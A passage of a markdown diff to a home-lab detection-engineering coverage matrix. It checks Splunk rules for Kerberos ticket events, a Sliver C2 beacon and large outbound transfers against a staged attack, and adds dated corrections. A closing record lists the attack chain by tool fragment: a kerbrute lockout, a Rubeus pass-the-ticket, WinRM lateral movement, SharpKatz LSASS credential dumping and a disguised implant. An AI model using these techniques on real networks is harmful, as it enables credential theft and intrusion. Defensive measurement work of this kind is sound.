+> 2. `splunkd` serves it. It did not, at first - `btool` reads the file, `| rest` reads memory, and
+>    for several minutes they disagreed: `ima_4768` returned `ne` while the file was already
+>    correct. A `savedsearch/_reload` against the app's namespace fixed it, after which `| rest`
+>    returned `da`.
+> 3. The rule returns the events it was blind to. It does:
+>
+> | `Account_Name` | `Service_Name` | Message type | Count | Source |
+> | -------------- | -------------- | ------------ | ----- | ------ |
+> | `SQLService` | `krbtgt` | TGT (AS-REP) | 1 | `192.168.182.138` |
+> | `fcastle` | `krbtgt` | TGT (AS-REP) | 1 | `192.168.182.133` |
+>
+> **Both are `4768`. Neither is `4769`.** The cell above inferred this from a control count; the
+> post-fix rule now produces it directly. The old rule was not under-scoped on these two tickets,
+> it was structurally incapable of returning either one at any threshold - and `fcastle`'s came
+> from `.133`, the attacker's own host.
+>
+> One divergence recorded rather than left silent: the instance kept the original one-line
+> `description`, while the repository carries the longer text explaining the two message types.
+> Behaviourally irrelevant, every other field identical, but it is drift of exactly the kind
+> [CASE-07](investigations/CASE-07-the-loudest-rule-is-not-in-the-repo.md) is about, so it is
+> written down here instead of being discovered later.
+
+**A method correction this deploy forces.** Every "the fix is applied" claim in this matrix so far
+has rested on the repository diff. That is not sufficient: for an interval of this deploy the file
+was right, `btool` agreed it was right, and the running rule still read only `4769`. Had AES
+enforcement been switched on in that window, `#13` would have measured
+`✗ silent → ✗ silent` for precisely the reason the fix existed to remove, and the matrix would have
+recorded "enforcement worked" over a rule that never changed. **A config edit is not a rule change
+until `| rest` says so.** Fixes held for step 8 are owed this three-step check, not a diff.
+
+**Why the before column could not have caught this on its own.** Pre-hardening, the rule is
+expected to be silent, so a silent result looks like confirmation. It took measuring a *different*
+phase - Pass-the-Ticket, which has no rule and therefore no cell - to find out that RC4 was
+present the whole time. A matrix built only from rules that exist cannot find the gaps between
+them.
+
+### #14 - Sliver C2 Beacon by JA4, phase 5a: ✓ fires on one of two hosts
+
+Measured on 6 November, written up in the same section. The shipped fingerprint matches the one
+the run produced exactly, with no drift from v3:
+
+| Host | Handshakes | Window | Mean interval | Jitter | Rule |
+| ---- | ---------- | ------ | ------------- | ------ | ---- |
+| SPIDERMAN (`.138`) | 11 | 12:04:15-12:09:15 | 30.0 s | 23.9 s | fires |
+| THEPUNISHER (`.137`) | 1 | - | n/a | n/a | silent |
+
+The fingerprint is present on both endpoints and the alert covers one, because `where count > 5`
+needs more than a single handshake to call something a beacon. The cell is recorded as `✓ fires`
+with that asymmetry named, since reading the alert alone loses half the evidence.
+
+> **Corrected 26 December 2026.** Both numbers in the SPIDERMAN row come from reading two processes as one.
+> Each reconnected every 60.0 s with less than 0.2 s of spread, for five minutes, until its session held.
+> THEPUNISHER's one handshake opened a session of 9.2 hours that this rule
+> [could not see](coverage-matrix-5-after-the-runs.md#both-c2-rules-fired-on-reconnects-and-neither-saw-a-session).
+
+---
+
+### #15 - Large Outbound Transfer, phases 11 and 12: ✓ fires on both exfils, plus one false positive
+
+`enableSched = 0`, so measured by running the search. Three rows:
+
+| `_time` | orig_h | MB out | ports | verdict |
+| ------- | ------ | ------ | ----- | ------- |
+| 6 Nov 17:20 | `192.168.182.137` | 14.3 | 80, 138, 443, **8080** | IPv4 exfil |
+| 6 Nov 17:30 | `fd15:...:336d:c973` | 66.8 | 136, 443, **8080**, 8081 | IPv6 exfil |
+| 6 Nov 16:40 | `192.168.182.137` | 12.5 | 80, 137, 138, 443 | ~~**false positive**~~ see the correction of 28 December below |
+
+Both exfiltration phases fire, including the IPv6 one - the rule's IPv6 branch works against a
+real transfer, which is the first time it has been exercised.
+
+**The third row, attributed.** The `values(resp_p)` list in the rule's output names which ports
+appeared and says nothing about how the bytes divide, so the row had to be broken down before it
+could be called anything:
+
+```
+... | where orig_h="192.168.182.137" AND _time>=...16:40 AND _time<...16:50
+| stats sum(orig_bytes) as bytes by resp_h resp_p service | sort -bytes
+```
+
+| resp_h | port | service | bytes |
+| ------ | ---- | ------- | ----- |
+| `20.209.97.107` | 443 | ssl | **13,091,342** |
+| `192.168.182.131` | 9997 | - | 2,573,830 |
+| `4.208.165.242` | 443 | ssl | 24,278 |
+| `192.168.182.255` | 137 | dns | 150 |
+
+One destination accounts for all of it: 12.5 MB of ordinary Microsoft HTTPS. A hypothesis that
+NetBIOS broadcast was inflating the total was wrong by four orders of magnitude - port 137
+contributed 150 bytes. And the forwarder exclusion works: 2.57 MB to `.131:9997` is in the raw
+data and absent from the rule's 12.48 MB sum.
+
+So this is the placeholder threshold doing exactly what its own description predicts: 10 MB per
+10 minutes was never calibrated and a single Windows service download clears it.
+
+> **Corrected 28 December 2026.** Neither ordinary nor a download. These bytes went out, and they are
+> [Defender sending the implant it had just met to Microsoft](coverage-matrix-5-after-the-runs.md#the-126-mb-upload-was-defender-sending-the-labs-implants-to-microsoft): event `2050` names
+> `C:\Temp\GlobalProtect_Update.exe` at 16:48:28, eleven seconds after the second flow began.
+
+**This row is also where the verbatim-search rule earned itself.** An independent measurement of
+the same window, taken from the same Splunk instance, read this traffic as *below* threshold and
+recorded it as background. It used a per-flow filter - `orig_bytes > 1000000`, then a table of
+individual connections - and by that reading it is correct: the two flows are 8,409,958 and
+4,205,343 bytes, and neither reaches 10 MB on its own. But the shipped rule does
+`bucket _time span=10m | stats sum(orig_bytes)` before it compares, and 8.4 + 4.2 = 12.6 MB in
+one bucket. The rule fires. The difference between the two readings is not the data - both runs
+saw the same bytes - it is that one applied the rule's aggregation and the other did not.
+
+That is worth more than the cell. A per-flow view of a volume rule inverts its verdict whenever
+an attacker, or Windows Update, splits a transfer; it is the same class of mistake as judging a
+threshold rule by eye. The exfil rows survive either reading because each is a single large PUT,
+which is precisely why the error would not have been caught on the true positives.
+
+**Which makes it the third instance of one pattern, and that pattern is the finding.** This false
+positive could not have appeared in the benign baseline, because the guests had no working egress
+during that window (the dated 6 November note in [the v4 README](README.md) has the measurements) - so the baseline measured `Large Outbound` against telemetry traffic only and found four rows,
+all of them monitoring. Alongside `#10` (a benign LSASS reader that needs a Sysmon restart the
+window contained none of) and `#2` (a fourth OneDrive binary that did not run in the window), that
+is three rules whose false-positive profile the benign window was structurally unable to measure.
+Three independent cases, one cause: **a false positive the baseline cannot see is a false positive
+whose trigger the baseline's conditions excluded.** For `#15` the excluded condition is the thing
+step 8 exists to fix, which means its threshold cannot be calibrated until that is done - the
+rule and the fix are waiting on the same event. (28 December 2026: two cases, not three. The `#15` row was not a
+false positive, as corrected above. `#10` and `#2` stand.)
+
+---
+
+## Before-run execution record (6 Nov) - the parity baseline for step 7
+
+Reconstructed from the session transcript (which spans 22 Oct onward and mixes the v3 run, the
+6 Nov before-run and step-7 prep). This is a **measurement map**, not an attack playbook: phase,
+account, the event the matrix independently recorded, and where the command itself lives. It is
+cross-checked against the matrix's own timestamps; the matches are the proof it is the right run.
+
+| Phase | Account | Measured event (independently recorded elsewhere in this matrix) | Command lives in |
+| ----- | ------- | ---------------------------------------------------------------- | ---------------- |
+| 1 recon | unauth | `userenum` ~11:03; `#11` silent (structural) | playbook PHASE 1.5, `/tmp/users60.txt` |
+| 2 spray | → `fcastle` recovered 11:32:01 | spray 11:32:00.913-01.425 | playbook PHASE 2, password `Password1` |
+| 2c lockout | `tstark` | `4740` lockout 11:32:05-06 | `kerbrute bruteuser tstark` |
+| 4a roast | `fcastle` | `4769` SQLService `0x12` **11:48:12.513**, and `fcastle` `4768` `0x17` **11:48:12.502** - the 11 ms gap this matrix already flags | playbook PHASE 4 |
+| 5 C2 | - | JA4 beacon on SPIDERMAN `.138` | implant ~~`MicrosoftEdgeUpdate.exe` (built `STEADY_HEIGHT.exe`)~~ `C:\Temp\GlobalProtect_Update.exe` ([corrected 28 December 2026](coverage-matrix-3-step-7.md#phase-5---sliver-c2-implant-2--fires--14-fingerprint-holds-threshold-slipped-by-the-session)) |
+| 6 PtT | `SQLService` | `4768` `0x17` **12:21:45.874** from `.138` | v3 Rubeus `asktgt ... /ptt` |
+| 7 WinRM | SQLService ticket | Zeek `.138`→`.137`:5985 | v3 `Invoke-Command -Authentication Kerberos` |
+| 8 LSASS | - | `#10` EID 10 | SharpKatz, v3 materials - **not in transcript; user-run** |
+
+**The chain is `fcastle` → `SQLService` → RC4 Pass-the-Ticket → WinRM → LSASS.** Step 7 reproduces
+this, not v3's `pparker` chain. The lab credentials are documented in `v2/01_lab_setup.md` and the
+command strings in the playbook and the v3 captures the phase register maps; they are not
+re-transcribed here.
+
+**Phase 8 is the one gap in the record:** the SharpKatz command and its timestamp are not in the
+transcript - that phase was run by the user from v3 materials. For step 7 the command comes from the
+v3 captures (SharpKatz `--Command logonpasswords`), and it must run on **both** hosts per the run
+plan.
